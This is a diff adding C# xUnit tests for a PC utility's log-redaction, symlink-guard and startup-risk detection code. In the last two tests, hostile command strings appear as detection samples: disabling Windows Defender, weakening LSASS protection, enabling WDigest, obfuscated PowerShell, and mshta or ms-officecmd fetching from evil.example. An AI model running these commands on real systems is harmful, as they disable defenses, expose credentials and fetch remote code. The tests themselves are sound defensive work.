@@ -1,3 +1,4 @@
+using System.IO;
 using PCMan.Helpers;
 using PCMan.Models;
 using Xunit;
@@ -329,5 +330,373 @@ public sealed class DiagnosticLogHelperTests
         Assert.Contains(@"C:\Users\<USER>;next=ok", once);
         Assert.Contains("/home/<USER>/bin", once);
         Assert.DoesNotContain("abdelrahman", once);
+    }
+
+    [Fact]
+    public void Cycle274_DottedIpJsonPrivacyAndNoReparseCacheCleanerGuardExternalTargets()
+    {
+        string rawJson = """{"log":"trace_203.0.113.55.log","oid":"1.2.3.4.5","bad":"999.999.999.999","win":"C:\\Users\\abdelrahman\\AppData","nix":"/home/abdelrahman/.cache","sg":"SG.PrefixToken123456.s4","auth":"Bearer brSecret88","cfg":"token=tokSecret77","pk":"--private-key=pkVal55"}""";
+        string once = DiagnosticLogHelper.SanitizeLogText(rawJson);
+        string twice = DiagnosticLogHelper.SanitizeLogText(once);
+        Assert.Equal(once, twice);
+
+        using var doc = System.Text.Json.JsonDocument.Parse(once);
+        Assert.Equal("trace_[REDACTED-IP].log", doc.RootElement.GetProperty("log").GetString());
+        Assert.Equal("1.2.3.4.5", doc.RootElement.GetProperty("oid").GetString());
+        Assert.Equal("999.999.999.999", doc.RootElement.GetProperty("bad").GetString());
+        Assert.Equal(@"C:\Users\<USER>\AppData", doc.RootElement.GetProperty("win").GetString());
+        Assert.Equal("/home/<USER>/.cache", doc.RootElement.GetProperty("nix").GetString());
+        Assert.Equal("[REDACTED]", doc.RootElement.GetProperty("sg").GetString());
+        Assert.Equal("Bearer [REDACTED]", doc.RootElement.GetProperty("auth").GetString());
+        Assert.Equal("token=[REDACTED]", doc.RootElement.GetProperty("cfg").GetString());
+        Assert.Equal("--private-key=[REDACTED]", doc.RootElement.GetProperty("pk").GetString());
+
+        Assert.Equal(11434, DiagnosticLogHelper.ParseLlmCommandLine(100, "llama-server", "--port 99999", 512).Port);
+
+        string root = Path.Combine(Path.GetTempPath(), $"pcman_c274_{Guid.NewGuid():N}");
+        string externalKeep = Path.Combine(root, "external_keep");
+        string cacheRoot = Path.Combine(root, "cache");
+        string subCache = Path.Combine(cacheRoot, "shader");
+        string junction = Path.Combine(cacheRoot, "nested_junction");
+        try
+        {
+            Directory.CreateDirectory(externalKeep);
+            Directory.CreateDirectory(subCache);
+            string keepFile = Path.Combine(externalKeep, "important.txt");
+            File.WriteAllText(keepFile, "DO_NOT_DELETE");
+            string junkFile = Path.Combine(subCache, "stale.bin");
+            File.WriteAllText(junkFile, "junk");
+
+            if (OperatingSystem.IsWindows())
+            {
+                using var p = System.Diagnostics.Process.Start(new System.Diagnostics.ProcessStartInfo
+                {
+                    FileName = "cmd.exe",
+                    Arguments = $"/c mklink /J \"{junction}\" \"{externalKeep}\"",
+                    CreateNoWindow = true,
+                    UseShellExecute = false
+                });
+                p!.WaitForExit(5000);
+                Assert.Equal(0, p.ExitCode);
+            }
+            else
+            {
+                Directory.CreateSymbolicLink(junction, externalKeep);
+            }
+
+            var (_, deletedCount) = PCMan.Services.StorageService.CleanCacheDirectories(new[] { cacheRoot });
+            Assert.Equal(1, deletedCount);
+            Assert.False(File.Exists(junkFile));
+            Assert.True(File.Exists(keepFile));
+            Assert.Equal("DO_NOT_DELETE", File.ReadAllText(keepFile));
+        }
+        finally
+        {
+            if (Directory.Exists(junction))
+            {
+                Directory.Delete(junction, recursive: false);
+            }
+            if (Directory.Exists(root))
+            {
+                Directory.Delete(root, recursive: true);
+            }
+        }
+    }
+
+    [Fact]
+    public void Cycle298_ParensRedactionShortSgAndRfc1122ThisNetworkTests()
+    {
+        string raw = @"(C:\Users\abdelrahman\pcman.log) (/home/abdelrahman/bin) (Bearer tokSec123) (token=secret999) SG.abcdefgh.ijkl src=0.10.20.30 peer=203.0.113.5";
+        string cleaned = DiagnosticLogHelper.SanitizeLogText(raw);
+        Assert.Equal(cleaned, DiagnosticLogHelper.SanitizeLogText(cleaned));
+        Assert.Contains(@"(C:\Users\<USER>\pcman.log)", cleaned);
+        Assert.Contains("(/home/<USER>/bin)", cleaned);
+        Assert.Contains("(Bearer [REDACTED])", cleaned);
+        Assert.Contains("(token=[REDACTED])", cleaned);
+        Assert.DoesNotContain("SG.abcdefgh.ijkl", cleaned);
+        Assert.Contains("src=0.10.20.30", cleaned);
+        Assert.Contains("peer=[REDACTED-IP]", cleaned);
+        Assert.DoesNotContain("203.0.113.5", cleaned);
+    }
+
+    [Fact]
+    public void Cycle342_ExtendedCredentialKeysAndServiceHardening_AreEnforced()
+    {
+        string raw = "proxy_password=pxSec11 smtp_pass=smSec22 db_password=dbSec33 x-auth-token: xaSec44 session_token=stSec55 id_token=idSec66 csrf_token=csSec77";
+        string cleaned = DiagnosticLogHelper.SanitizeLogText(raw);
+        Assert.Equal(cleaned, DiagnosticLogHelper.SanitizeLogText(cleaned));
+        Assert.DoesNotContain("pxSec11", cleaned);
+        Assert.DoesNotContain("smSec22", cleaned);
+        Assert.DoesNotContain("dbSec33", cleaned);
+        Assert.DoesNotContain("xaSec44", cleaned);
+        Assert.DoesNotContain("stSec55", cleaned);
+        Assert.DoesNotContain("idSec66", cleaned);
+        Assert.DoesNotContain("csSec77", cleaned);
+        Assert.Contains("proxy_password=[REDACTED]", cleaned);
+        Assert.Contains("smtp_pass=[REDACTED]", cleaned);
+        Assert.Contains("db_password=[REDACTED]", cleaned);
+    }
+
+    [Fact]
+    public void Cycle376_RedactsNonnumericPortXsrfZoneIpv6_AndBlocksJunctionWrites()
+    {
+        string raw =
+            "InvalidURL: nonnumeric port: 'alice:SuperPass99@198.51.100.42' " +
+            "x-csrf-token: xcs11 csrftoken=dj22 X-XSRF-Token: ax33 " +
+            "peer=[2001:4860:4860::8888%eth0] loop=[::1%lo]";
+        string once = DiagnosticLogHelper.SanitizeLogText(raw);
+        Assert.Equal(once, DiagnosticLogHelper.SanitizeLogText(once));
+        Assert.DoesNotContain("alice", once);
+        Assert.DoesNotContain("SuperPass99", once);
+        Assert.DoesNotContain("xcs11", once);
+        Assert.DoesNotContain("dj22", once);
+        Assert.DoesNotContain("ax33", once);
+        Assert.DoesNotContain("2001:4860:4860::8888", once);
+        Assert.Contains("[REDACTED-IP]", once);
+        Assert.Contains("[::1%lo]", once);
+
+        Assert.True(DiagnosticLogHelper.HasSymlinkOrJunctionInPath("C:\\bad\ndir\\out.csv"));
+
+        string tempDir = Path.Combine(Path.GetTempPath(), $"pcman_c376_junc_{Guid.NewGuid():N}");
+        string realDir = Path.Combine(tempDir, "real_logs");
+        string linkDir = Path.Combine(tempDir, "link_logs");
+        Directory.CreateDirectory(realDir);
+        try
+        {
+            if (OperatingSystem.IsWindows())
+            {
+                using var p = System.Diagnostics.Process.Start(new System.Diagnostics.ProcessStartInfo
+                {
+                    FileName = "cmd.exe",
+                    Arguments = $"/c mklink /J \"{linkDir}\" \"{realDir}\"",
+                    CreateNoWindow = true,
+                    UseShellExecute = false
+                });
+                p!.WaitForExit(5000);
+                Assert.Equal(0, p.ExitCode);
+            }
+            else
+            {
+                Directory.CreateSymbolicLink(linkDir, realDir);
+            }
+
+            var rec = new PCMan.Services.TelemetryRecorderService(linkDir);
+            var ex = Assert.Throws<UnauthorizedAccessException>(() => rec.StartRecording());
+            Assert.Contains("symlink/junction", ex.Message);
+            Assert.False(rec.IsRecording);
+        }
+        finally
+        {
+            if (Directory.Exists(linkDir)) Directory.Delete(linkDir, recursive: false);
+            if (Directory.Exists(tempDir)) Directory.Delete(tempDir, recursive: true);
+        }
+    }
+
+    [Fact]
+    public void SanitizeLogText_And_SettingsService_Cycle400_Guards()
+    {
+        // 1. ApiKey / Api-Key / X-XSRF-Token scrubbing + idempotency + bare IPv6 %zone
+        const string raw =
+            "Authorization: ApiKey Secret~Key_987654 " +
+            "Proxy-Authorization: Api-Key Proxy~Secret_1234 " +
+            "standalone ApiKey standalone~Key12345 " +
+            "X-XSRF-Token: xsrf_abc99 " +
+            "remote=2001:4860:4860::8888%eth0 mapped=::ffff:203.0.113.5%eth0 local=fe80::1%eth0";
+
+        string once = DiagnosticLogHelper.SanitizeLogText(raw);
+        string twice = DiagnosticLogHelper.SanitizeLogText(once);
+        Assert.Equal(once, twice);
+        Assert.DoesNotContain("Secret~Key_987654", once);
+        Assert.DoesNotContain("Proxy~Secret_1234", once);
+        Assert.DoesNotContain("standalone~Key12345", once);
+        Assert.DoesNotContain("xsrf_abc99", once);
+        Assert.DoesNotContain("2001:4860:4860::8888", once);
+        Assert.DoesNotContain("203.0.113.5", once);
+        Assert.DoesNotContain("[REDACTED-IP]%eth0", once);
+        Assert.Contains("fe80::1%eth0", once);
+
+        // 2. SettingsService refuses symlink/junction targets for both Save and Load
+        string tempDir = Path.Combine(Path.GetTempPath(), $"pcman_c400_settings_{Guid.NewGuid():N}");
+        string realDir = Path.Combine(tempDir, "real");
+        string linkDir = Path.Combine(tempDir, "link");
+        Directory.CreateDirectory(realDir);
+        string sentinelTarget = Path.Combine(realDir, "settings.json");
+        File.WriteAllText(sentinelTarget, "{\"AutoCoolThresholdCelsius\":91}");
+        try
+        {
+            if (OperatingSystem.IsWindows())
+            {
+                using var p = System.Diagnostics.Process.Start(new System.Diagnostics.ProcessStartInfo
+                {
+                    FileName = "cmd.exe",
+                    Arguments = $"/c mklink /J \"{linkDir}\" \"{realDir}\"",
+                    CreateNoWindow = true,
+                    UseShellExecute = false
+                });
+                p!.WaitForExit(5000);
+                Assert.Equal(0, p.ExitCode);
+            }
+            else
+            {
+                Directory.CreateSymbolicLink(linkDir, realDir);
+            }
+
+            var svc = new PCMan.Services.SettingsService(Path.Combine(linkDir, "settings.json"));
+            var loaded = svc.Load();
+            Assert.NotEqual(91, loaded.AutoCoolThresholdCelsius);
+            svc.Save(new PCMan.Models.AppSettings { AutoCoolThresholdCelsius = 77 });
+            Assert.Contains("91", File.ReadAllText(sentinelTarget));
+        }
+        finally
+        {
+            if (Directory.Exists(linkDir)) Directory.Delete(linkDir, recursive: false);
+            if (Directory.Exists(tempDir)) Directory.Delete(tempDir, recursive: true);
+        }
+    }
+
+    [Fact]
+    public void SanitizeLogText_ApiKeyLookahead_FailClosedSymlink_BoundedRead_And_AtomicWrite_Cycle424()
+    {
+        // 1. (?<!-) CLI guard & token=ApiKey lookahead preserve scheme tag and idempotence
+        const string sample =
+            "token=ApiKey Secret~Key_1234 " +
+            "hdr=Api-Key Proxy~Secret_99 " +
+            "standalone ApiKey standAlone~Key123 " +
+            "--api-key cliSecret99 " +
+            "note=the apikey is missing";
+        string once = DiagnosticLogHelper.SanitizeLogText(sample);
+        Assert.Equal(once, DiagnosticLogHelper.SanitizeLogText(once));
+        Assert.DoesNotContain("Secret~Key_1234", once);
+        Assert.DoesNotContain("Proxy~Secret_99", once);
+        Assert.DoesNotContain("standAlone~Key123", once);
+        Assert.DoesNotContain("cliSecret99", once);
+        Assert.Contains("token=ApiKey [REDACTED]", once);
+        Assert.Contains("--api-key [REDACTED]", once);
+        Assert.Contains("the apikey is missing", once);
+
+        // 2. Fail-closed HasSymlinkOrJunctionInPath on blank/null/control paths
+        Assert.True(DiagnosticLogHelper.HasSymlinkOrJunctionInPath(null));
+        Assert.True(DiagnosticLogHelper.HasSymlinkOrJunctionInPath(""));
+        Assert.True(DiagnosticLogHelper.HasSymlinkOrJunctionInPath("   "));
+        Assert.True(DiagnosticLogHelper.HasSymlinkOrJunctionInPath("bad\x01path.json"));
+
+        // 3. Atomic write & bounded ReadSafeTextFile + oversized SettingsService fallback
+        string tempDir = Path.Combine(Path.GetTempPath(), $"pcman_c424_{Guid.NewGuid():N}");
+        Directory.CreateDirectory(tempDir);
+        try
+        {
+            string outFile = Path.Combine(tempDir, "nested", "data.txt");
+            DiagnosticLogHelper.WriteAtomicUtf8Text(outFile, "hello world");
+            Assert.Equal("hello world", DiagnosticLogHelper.ReadSafeTextFile(outFile, maxBytes: 64));
+            Assert.Throws<InvalidDataException>(() => DiagnosticLogHelper.ReadSafeTextFile(outFile, maxBytes: 4));
+
+            string bigSettings = Path.Combine(tempDir, "settings_big.json");
+            File.WriteAllText(bigSettings, "{\"AutoCoolThresholdCelsius\":90,\"Extra\":\"" + new string('a', 1024) + "\"}");
+            Assert.Throws<InvalidDataException>(() => DiagnosticLogHelper.ReadSafeTextFile(bigSettings, maxBytes: 128));
+            var svc = new PCMan.Services.SettingsService(bigSettings);
+            var ok = svc.Load();
+            Assert.Equal(90, ok.AutoCoolThresholdCelsius);
+        }
+        finally
+        {
+            if (Directory.Exists(tempDir)) Directory.Delete(tempDir, recursive: true);
+        }
+    }
+
+    [Fact]
+    public void SanitizeLogText_HyphenBearerProseCliFlags_And_StartupDefenderTamper_Cycle455()
+    {
+        // 1. Hyphenated Bearer nodeIDs & CLI flags redact while compound prose stays intact
+        const string sample =
+            "node[foo-Bearer tokNode88] " +
+            "[203.0.113.55-Bearer tokSecret77] " +
+            "--api-key cliSec99, " +
+            "-token singleHyphen99 " +
+            "non-bearer header non-bearer check-up non-secret value non-secret=keepme post-token summary";
+
+        string once = DiagnosticLogHelper.SanitizeLogText(sample);
+        string twice = DiagnosticLogHelper.SanitizeLogText(once);
+        Assert.Equal(once, twice);
+        Assert.DoesNotContain("tokNode88", once);
+        Assert.DoesNotContain("tokSecret77", once);
+        Assert.DoesNotContain("cliSec99", once);
+        Assert.DoesNotContain("singleHyphen99", once);
+        Assert.DoesNotContain("203.0.113.55", once);
+        Assert.Contains("node[foo-Bearer [REDACTED]]", once);
+        Assert.Contains("[[REDACTED-IP]-Bearer [REDACTED]]", once);
+        Assert.Contains("--api-key [REDACTED],", once);
+        Assert.Contains("-token [REDACTED]", once);
+        Assert.Contains("non-bearer header", once);
+        Assert.Contains("non-bearer check-up", once);
+        Assert.Contains("non-secret value", once);
+        Assert.Contains("non-secret=keepme", once);
+        Assert.Contains("post-token summary", once);
+
+        // 2. StartupService catches IOAVProtection/ArchiveScanning & Registry Defender tampering + rejects control chars in AddStartupEntry
+        var (ioavRisk, ioavReason) = PCMan.Services.StartupService.EvaluateStartupRisk(
+            "powershell Set-MpPreference -DisableIOAVProtection $true -DisableArchiveScanning $true");
+        Assert.Equal("High", ioavRisk);
+        Assert.Contains("Security defense", ioavReason);
+
+        var (regRisk, regReason) = PCMan.Services.StartupService.EvaluateStartupRisk(
+            @"reg add ""HKLM\SOFTWARE\Policies\Microsoft\Windows Defender\Real-Time Protection"" /v DisableRealtimeMonitoring /d 1 /f");
+        Assert.Equal("High", regRisk);
+        Assert.Contains("Security defense", regReason);
+
+        var svc = new PCMan.Services.StartupService();
+        Assert.False(svc.AddStartupEntry("bad\rname", @"C:\Tools\ok.exe"));
+        Assert.False(svc.AddStartupEntry("okname", "C:\\Tools\\bad\0.exe"));
+    }
+
+    [Fact]
+    public void SanitizeLogText_QueryAmpAuthHyphen_And_StartupDeobfRegTamper_Cycle522()
+    {
+        // 1. URL query secret scrubbing preserves '&next=...' while redacting auth= and compound hyphenated secrets, preserving non-auth=keep
+        const string sample =
+            "https://example.org/cb?token=secVal99&next=dashboard&non-auth=keep&auth=RealAuth77 " +
+            "app-token=HyphenTok88 helper-203.0.113.77-token=secretVal99.cmd " +
+            "Bearer tokBearer99&keep=1 --api-key cliSec99&stay=1";
+        string cleaned = DiagnosticLogHelper.SanitizeLogText(sample);
+        Assert.DoesNotContain("secVal99", cleaned);
+        Assert.DoesNotContain("RealAuth77", cleaned);
+        Assert.DoesNotContain("HyphenTok88", cleaned);
+        Assert.DoesNotContain("secretVal99", cleaned);
+        Assert.DoesNotContain("tokBearer99", cleaned);
+        Assert.DoesNotContain("cliSec99", cleaned);
+        Assert.DoesNotContain("203.0.113.77", cleaned);
+        Assert.Contains("token=[REDACTED]&next=dashboard&non-auth=keep&auth=[REDACTED]", cleaned);
+        Assert.Contains("app-token=[REDACTED]", cleaned);
+        Assert.Contains("helper-[REDACTED-IP]-token=[REDACTED]", cleaned);
+        Assert.Contains("Bearer [REDACTED]&keep=1", cleaned);
+        Assert.Contains("--api-key [REDACTED]&stay=1", cleaned);
+
+        // 2. StartupService deobfuscates caret/backtick obfuscation and detects LSASS PPL/WDigest/PUA/Service/officecmd threats
+        var (caretPsRisk, _) = PCMan.Services.StartupService.EvaluateStartupRisk("cmd /c p^o^w^e^r^s^h^e^l^l -e^n^c SQBFAFg=");
+        Assert.Equal("High", caretPsRisk);
+
+        var (lolRisk, _) = PCMan.Services.StartupService.EvaluateStartupRisk("c`m`d /c m`s`h`t`a https://evil.example/a.hta");
+        Assert.Equal("High", lolRisk);
+
+        var (pplRisk, _) = PCMan.Services.StartupService.EvaluateStartupRisk(
+            @"reg add HKLM\SYSTEM\CurrentControlSet\Control\Lsa /v RunAsPPL /t REG_DWORD /d 0 /f");
+        Assert.Equal("High", pplRisk);
+
+        var (wdigestRisk, _) = PCMan.Services.StartupService.EvaluateStartupRisk(
+            @"reg add HKLM\SYSTEM\CurrentControlSet\Control\SecurityProviders\WDigest /v UseLogonCredential /t REG_DWORD /d 1 /f");
+        Assert.Equal("High", wdigestRisk);
+
+        var (puaRisk, _) = PCMan.Services.StartupService.EvaluateStartupRisk("Set-MpPreference -PUAProtection Disabled");
+        Assert.Equal("High", puaRisk);
+
+        var (svcKillRisk, _) = PCMan.Services.StartupService.EvaluateStartupRisk("powershell Stop-Service WinDefend -Force");
+        Assert.Equal("High", svcKillRisk);
+
+        var (officeRisk, _) = PCMan.Services.StartupService.EvaluateStartupRisk("cmd /c start ms-officecmd:ofe|u|https://evil.example");
+        Assert.Equal("High", officeRisk);
+
+        // Hardening registry commands remain Low
+        var (hardenedPplRisk, _) = PCMan.Services.StartupService.EvaluateStartupRisk(
+            @"reg add HKLM\SYSTEM\CurrentControlSet\Control\Lsa /v RunAsPPL /t REG_DWORD /d 1 /f");
+        Assert.Equal("Low", hardenedPplRisk);
     }
 }
